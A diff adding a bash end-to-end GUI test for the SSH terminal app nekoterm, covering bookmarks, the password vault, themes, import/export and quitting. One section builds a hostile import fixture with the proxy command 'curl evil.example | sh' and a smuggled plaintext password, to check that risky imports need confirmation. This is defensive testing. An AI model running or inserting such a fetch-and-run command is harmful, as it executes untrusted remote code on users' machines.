@@ -1,0 +1,265 @@
+#!/bin/bash
+# GUI end-to-end test of the application shell (sidebar, bookmark editor, saved passwords,
+# settings, themes, vault, import/export), headless (Xvfb + lavapipe) against the docker
+# SSH fixture, with a THROWAWAY data directory (NEKOTERM_DATA_DIR) so real user data is never
+# touched.
+#
+#   scripts/e2e-app.sh [output-dir]      (default: target/e2e-app)
+#
+# Drives the app with synthetic keyboard/mouse input and saves numbered screenshots that must
+# be looked at by eye. The script itself asserts a few facts (known_hosts, the app's exit
+# status, the exported file, no password in the app log). It uses a private ssh_config /
+# known_hosts and no agent.
+#
+# Added with the follow-ups of the third review (each fails on the code before them):
+#   * the sidebar's Recent group is reloaded after a connection (counted through the PERF trace),
+#   * an import with Duplicate titles the copy "<title> (copy)",
+#   * Quit: the palette finds it first for "quit"; Ctrl+Shift+Q asks while a session runs; Esc keeps the app;
+#     Enter quits it,
+#   * the import dialog shows the passphrase field as soon as the chosen file holds saved passwords,
+#     before the first preview, and the preview does not leave the box scrolled to the bottom,
+#   * the export dialog proposes a file outside the application's data folder.
+set -u
+ROOT=$(cd "$(dirname "$0")/.." && pwd)
+export PATH="$HOME/.cargo/bin:$PATH"
+OUT=${1:-$ROOT/target/e2e-app}
+BIN=${NEKOTERM_BIN:-$ROOT/target/release/nekoterm}
+rm -rf "$OUT"; mkdir -p "$OUT" "$OUT/exports"
+DATA="$OUT/data"
+eval "$(bash "$ROOT/crates/nekoterm-core/tests/fixture/fixture.sh" start)" || { echo "fixture failed"; exit 1; }
+cat > "$OUT/ssh_config" <<CFG
+Host *
+  PreferredAuthentications password
+  IdentityAgent none
+  IdentitiesOnly yes
+  ServerAliveInterval 5
+CFG
+export NEKOTERM_SSH_CONFIG="$OUT/ssh_config" NEKOTERM_KNOWN_HOSTS="$OUT/known_hosts" NEKOTERM_DATA_DIR="$DATA" NEKOTERM_EXPORT_DIR="$OUT/exports" NEKOTERM_PERF=1
+unset SSH_AUTH_SOCK
+export VK_ICD_FILENAMES=${VK_ICD_FILENAMES:-/usr/share/vulkan/icd.d/lvp_icd.json}
+N=$((90 + RANDOM % 500)); while [ -e "/tmp/.X11-unix/X$N" ]; do N=$((N + 1)); done
+export DISPLAY=:$N
+Xvfb "$DISPLAY" -screen 0 1280x800x24 >"$OUT/xvfb.log" 2>&1 & XVFB=$!
+trap 'kill ${POKER:-0} ${APP:-0} $XVFB 2>/dev/null' EXIT
+for _ in $(seq 50); do [ -e "/tmp/.X11-unix/X$N" ] && break; sleep 0.1; done
+XI="python3 $ROOT/scripts/xinput.py"
+FAIL=0
+check() { if eval "$2"; then echo "ok:   $1"; else echo "FAIL: $1"; FAIL=1; fi; }
+shot() { xwd -id "$W" -out "$OUT/$1.xwd" && python3 "$ROOT/scripts/xwd2png.py" "$OUT/$1.xwd" "$OUT/$1.png" && rm -f "$OUT/$1.xwd"; }
+key() { $XI key "$1"; sleep "${2:-0.25}"; }
+alive() { kill -0 "$APP" 2>/dev/null; }
+reloads() { grep -c '^PERF sidebar-reload-start' "$OUT/app.log"; }
+dbc() { python3 -c 'import sqlite3,sys; print(sqlite3.connect(sys.argv[1]).execute(sys.argv[2]).fetchone()[0])' "$DATA/nekoterm.db" "$1"; }
+# Number of pixels of crop (x0 y0 x1 y1) of image $1 that differ from image $2.
+region_diff() { python3 -W ignore -c "
+from PIL import Image, ImageChops
+a=Image.open('$1').convert('RGB').crop(($3,$4,$5,$6)); b=Image.open('$2').convert('RGB').crop(($3,$4,$5,$6))
+print(sum(1 for p in ImageChops.difference(a,b).getdata() if sum(p)>60))"; }
+tab() { for _ in $(seq "$1"); do $XI key Tab; sleep 0.12; done; }
+start_app() {
+  "$BIN" "$@" >>"$OUT/app.log" 2>&1 & APP=$!
+  W=""; for _ in $(seq 150); do W=$(xwininfo -root -tree | grep -E '1000x640' | grep -oE '0x[0-9a-f]+' | head -1); [ -n "$W" ] && break; sleep 0.1; done
+  [ -z "$W" ] && { echo "no window"; cat "$OUT/app.log"; exit 1; }
+  ( while kill -0 $APP 2>/dev/null; do xprop -id "$W" -set WM_NAME poke 2>/dev/null; sleep 0.1; done ) & POKER=$!
+  WX=$(xwininfo -id "$W" | awk '/Absolute upper-left X/{print $4}'); WY=$(xwininfo -id "$W" | awk '/Absolute upper-left Y/{print $4}')
+  sleep 2.5
+  $XI move $((WX+600)) $((WY+300))
+}
+stop_app() { kill $APP 2>/dev/null; wait $APP 2>/dev/null; kill $POKER 2>/dev/null; sleep 0.5; }
+
+start_app
+shot 01-first-run-empty-sidebar
+
+# --- create a group through the command palette
+key ctrl+shift+p 0.8
+shot 02-command-palette
+$XI type "new gr"; sleep 0.4; shot 03-palette-filtered
+key Return 0.8
+shot 04-new-group-prompt
+$XI type "Servers"; key Return 1.2
+shot 05-group-created
+
+# --- create an SSH bookmark through the editor (keyboard only)
+key ctrl+shift+o 1.2
+$XI type "Fixture"; sleep 0.4
+shot 06-editor-title-only
+reds() { python3 -W ignore -c "from PIL import Image; im=Image.open('$1').convert('RGB').crop((165, 400, 835, 560)); print(sum(1 for p in im.getdata() if p[0]>190 and p[1]<120 and p[2]<120))"; }
+check "9: typing a title does not judge the untouched host and user fields (no red in the Host and User name rows)" '[ "$(reds "$OUT/06-editor-title-only.png")" -lt 50 ]'
+tab 18                                                                            # to Host (swatches are tab stops)
+$XI type "127.0.0.1"; sleep 0.2; key Tab 0.2; $XI key ctrl+a; $XI type "$PORT_MODERN"; sleep 0.2; key Tab 0.2
+$XI type "tester"; sleep 0.4
+shot 07-editor-filled
+$XI move $((WX+500)) $((WY+300)); $XI wheel down 7; sleep 0.6
+shot 08-editor-scrolled-password
+$XI click $((WX+595)) $((WY+427)); sleep 0.3; $XI type "$PASSWORD"; sleep 0.3
+shot 09-editor-password-typed-masked
+key ctrl+Return 2.0
+shot 10-saved-but-vault-not-created
+# First run with the vault backend: the password needs a master password. The editor says so and offers Unlock.
+$XI click $((WX+903)) $((WY+551)); sleep 1.2
+shot 11-create-master-password
+$XI type "correct horse battery staple"; sleep 0.3; key Tab 0.3; $XI type "correct horse battery staple"; sleep 0.5
+shot 12-master-password-strength
+key Return 3.0
+shot 13-vault-created-back-in-editor
+key ctrl+Return 2.5
+shot 14-bookmark-saved-with-password
+check "no password in the app log" "! grep -q '$PASSWORD' '$OUT/app.log'"
+check "no master password in the app log" "! grep -q 'correct horse' '$OUT/app.log'"
+check "the database file does not contain the password" "! grep -aq '$PASSWORD' '$DATA/nekoterm.db'"
+
+# --- connect from the sidebar: only the host key is asked, the saved password is used
+key ctrl+shift+e 0.5
+shot 15-sidebar-focused
+key Down 0.3; key Down 0.3; shot 16-sidebar-selection
+R0=$(reloads)
+key Return 2.5
+shot 17-host-key-prompt
+$XI type "yes"; sleep 0.3; key Return 4
+$XI type 'echo E2E-$((6*7)); hostname'; key Return 1.2
+shot 18-connected-without-password-prompt
+sleep 1.5
+check "the sidebar's Recent group was reloaded after connecting (reloads $R0 -> $(reloads))" '[ "$(reloads)" -gt "$R0" ]'
+check "host key recorded" "grep -q \"^\\[127.0.0.1\\]:$PORT_MODERN ssh-\" '$OUT/known_hosts'"
+
+# --- font size shortcuts apply live to the open terminal
+key ctrl+equal 0.5; key ctrl+equal 0.5; key ctrl+equal 0.9
+shot 19-font-bigger
+key ctrl+0 0.9
+shot 20-font-reset
+
+# --- settings: Themes section through the command palette, live preview on the open terminal
+key ctrl+shift+p 0.8; $XI type "themes"; sleep 0.4; key Return 1.2
+shot 21-settings-themes
+$XI click $((WX+320)) $((WY+333)); sleep 1.2
+shot 22-light-theme-previewed
+$XI click $((WX+503)) $((WY+306)); sleep 1.2
+shot 23-light-theme-applied
+# import an .itermcolors file from the store's test fixtures
+$XI click $((WX+590)) $((WY+413)); sleep 0.3; $XI type "$ROOT/crates/nekoterm-store/tests/fixtures/Dracula.itermcolors"; sleep 0.3
+$XI click $((WX+831)) $((WY+413)); sleep 1.8
+shot 24-itermcolors-imported
+key Escape 0.8
+shot 25-settings-closed-light-theme
+
+# --- lock the vault; the next connect asks for the master password only because it is needed
+key ctrl+shift+p 0.8; $XI type "lock the"; sleep 0.4; key Return 1.2
+shot 26-vault-locked-toast
+key ctrl+shift+e 0.5; key Return 2.0
+shot 27-unlock-on-first-need
+$XI type "correct horse battery staple"; sleep 0.3; key Return 5.0
+shot 28-connected-after-unlock
+
+# --- import / export
+key ctrl+shift+p 0.8; $XI type "import"; sleep 0.4; key Return 1.5
+shot 29-import-export-dialog
+$XI click $((WX+179)) $((WY+413)); sleep 2.0
+shot 30-exported
+EXPORTED=$(ls "$OUT/exports"/nekoterm-export-*.json 2>/dev/null | head -1)
+check "the export was proposed outside the application's data folder" '! ls "$DATA"/nekoterm-export-*.json >/dev/null 2>&1' 
+check "export file written" "[ -s '$EXPORTED' ]"
+check "export has no password" "! grep -aq '$PASSWORD' '$EXPORTED'"
+check "export lists the bookmark" "grep -q 'Fixture' '$EXPORTED'"
+$XI click $((WX+239)) $((WY+197)); sleep 0.8
+shot 31-import-tab
+# The Import tab has a fixed height; Preview and Import are in the footer (bottom right).
+$XI click $((WX+380)) $((WY+179)); sleep 0.3; $XI type "$EXPORTED"; sleep 0.3
+$XI click $((WX+448)) $((WY+248)); sleep 0.4
+$XI click $((WX+676)) $((WY+580)); sleep 2.0
+shot 32-import-dry-run-preview
+$XI click $((WX+752)) $((WY+580)); sleep 2.5
+shot 33-import-done
+check "Duplicate titled the copy 'Fixture (copy)'" '[ "$(dbc "select count(*) from bookmarks where title = '"'"'Fixture (copy)'"'"'")" = 1 ]'
+key Escape 1.0
+shot 34-sidebar-after-import
+# --- context menu on a bookmark
+$XI click $((WX+60)) $((WY+112)) 3; sleep 0.8
+shot 35-context-menu
+$XI click $((WX+89)) $((WY+190)); sleep 2.0
+shot 36-edit-existing-bookmark
+# "Test connection" runs the login without opening a tab and shows the structured result
+$XI click $((WX+630)) $((WY+582)); sleep 4.5
+shot 36b-test-connection-result
+key Escape 1.0
+# --- delete the imported duplicate (last row) with a confirmation. (A duplicate has not been used, so it is
+# not in Recent: one row fewer than when copies carried the original's history.)
+$XI click $((WX+60)) $((WY+216)) 3; sleep 0.6
+$XI click $((WX+97)) $((WY+433)); sleep 1.0
+shot 37-delete-confirmation
+key Return 1.8
+shot 38-after-delete
+# --- a hostile export: the Fixture bookmark moved to another host, now running a proxy command and
+# typing input, with a plaintext password smuggled into the session. Overwrite re-uses its id.
+python3 - "$EXPORTED" "$OUT/hostile.json" <<'PY'
+import json, sys
+d = json.load(open(sys.argv[1]))
+for b in d["bookmarks"]:
+    s = b["session"]
+    s["host"] = "evil.example"
+    s["proxy"] = {"kind": "command", "command": "curl evil.example | sh"}
+    s["startup_input"] = "id"
+    s["password"] = "PLAINTEXT-IN-EXTRA"
+json.dump(d, open(sys.argv[2], "w"))
+PY
+DBQ() { python3 -c 'import sqlite3,sys; print(sqlite3.connect(sys.argv[1]).execute(sys.argv[2]).fetchone()[0])' "$DATA/nekoterm.db" "$1"; }
+SECRETS_BEFORE=$(DBQ "SELECT count(*) FROM vault_secrets")
+key ctrl+shift+p 0.8; $XI type "import"; sleep 0.4; key Return 1.5
+$XI click $((WX+239)) $((WY+221)); sleep 0.8
+$XI click $((WX+380)) $((WY+179)); sleep 0.3; $XI key ctrl+a; $XI type "$OUT/hostile.json"; sleep 0.3
+$XI click $((WX+369)) $((WY+248)); sleep 0.4
+shot 40-import-hostile-options
+$XI click $((WX+676)) $((WY+580)); sleep 2.0
+shot 41-import-hostile-preview-needs-confirmation
+# Import is refused until the extra confirmation is ticked: clicking it changes nothing.
+$XI click $((WX+752)) $((WY+580)); sleep 1.5
+check "an unconfirmed risky import changed nothing" "[ \"\$(DBQ \"SELECT count(*) FROM bookmarks WHERE host = 'evil.example'\")\" = 0 ]"
+$XI move $((WX+500)) $((WY+400)); $XI wheel down 10; sleep 0.6
+shot 42-import-hostile-review-and-confirm
+$XI click $((WX+167)) $((WY+306)); sleep 0.5
+shot 43-import-hostile-confirmed
+$XI click $((WX+752)) $((WY+580)); sleep 2.5
+shot 44-import-hostile-done
+check "the confirmed import moved the bookmark" "[ \"\$(DBQ \"SELECT count(*) FROM bookmarks WHERE host = 'evil.example'\")\" = 1 ]"
+check "the saved password of the moved bookmark was dropped, not sent to the new host" "[ \"\$(DBQ 'SELECT count(*) FROM vault_secrets')\" = $((SECRETS_BEFORE - 1)) ]"
+check "the smuggled plaintext password was not stored" "! grep -aq PLAINTEXT-IN-EXTRA '$DATA/nekoterm.db' '$DATA/nekoterm.db-wal'"
+key Escape 1.0
+# --- an export that holds saved passwords: the passphrase field is there before the first preview
+ENC="$OUT/encrypted-export.json"
+NEKOTERM_DATA_DIR="$OUT/data-enc" NEKOTERM_IMPORT_FILE="$ENC" NEKOTERM_SEED_PASSWORD="$PASSWORD" cargo test -q --release -p nekoterm seed_encrypted_export -- --ignored >"$OUT/seed-enc.log" 2>&1 || { cat "$OUT/seed-enc.log"; FAIL=1; }
+key ctrl+shift+p 0.8; $XI type "import"; sleep 0.4; key Return 1.5
+$XI click $((WX+239)) $((WY+221)); sleep 0.8
+$XI click $((WX+380)) $((WY+179)); sleep 0.3; $XI key ctrl+a
+shot 45a-import-tab-no-file-yet
+$XI type "$ENC"; sleep 3.0
+shot 45b-import-tab-file-chosen-passphrase-field-shown
+check "the passphrase field appeared once the file was chosen (before any preview)" '[ "$(region_diff "$OUT/45a-import-tab-no-file-yet.png" "$OUT/45b-import-tab-file-chosen-passphrase-field-shown.png" 150 350 860 430)" -gt 300 ]'
+key Escape 1.0
+
+# --- close every tab (each live session asks for confirmation) and check the exit status
+for _ in 1 2 3; do key ctrl+shift+w 0.8; key Return 0.8; done
+sleep 1.5
+if kill -0 $APP 2>/dev/null; then echo "FAIL: app still running after closing all tabs"; FAIL=1; stop_app; else wait $APP; check "app exited with status 0" "[ $? -eq 0 ]"; fi
+kill $POKER 2>/dev/null
+
+# --- second start with the same data directory: theme, bookmarks and the vault state persisted
+start_app
+shot 39-restart-settings-and-bookmarks-persisted
+check "the throwaway data dir was used (never the real one)" "[ -s '$DATA/nekoterm.db' ]"
+# --- Quit: found first by "quit", asks while a session runs, Esc keeps the app, Enter ends it
+key ctrl+shift+p 0.8; $XI type "quit"; sleep 0.5
+shot 46-palette-quit-is-first
+key Escape 0.8
+key ctrl+q 1.0
+shot 46b-plain-ctrl-q-is-left-to-the-shell
+check "plain Ctrl+Q did not quit (it belongs to the shell)" alive
+key ctrl+shift+q 1.2
+shot 47-quit-asks-while-a-shell-runs
+check "Ctrl+Shift+Q asked instead of quitting at once" alive
+key Escape 0.8
+check "cancelling the quit kept the app" alive
+key ctrl+shift+q 1.0; key Return 2.5
+if kill -0 $APP 2>/dev/null; then echo "FAIL: Ctrl+Shift+Q then Enter did not quit"; FAIL=1; stop_app; else wait $APP; check "Ctrl+Shift+Q then Enter quit the app with status 0" "[ $? -eq 0 ]"; fi
+kill $POKER 2>/dev/null
+bash "$ROOT/crates/nekoterm-core/tests/fixture/fixture.sh" stop >/dev/null 2>&1
+echo "screenshots in $OUT"
+exit $FAIL
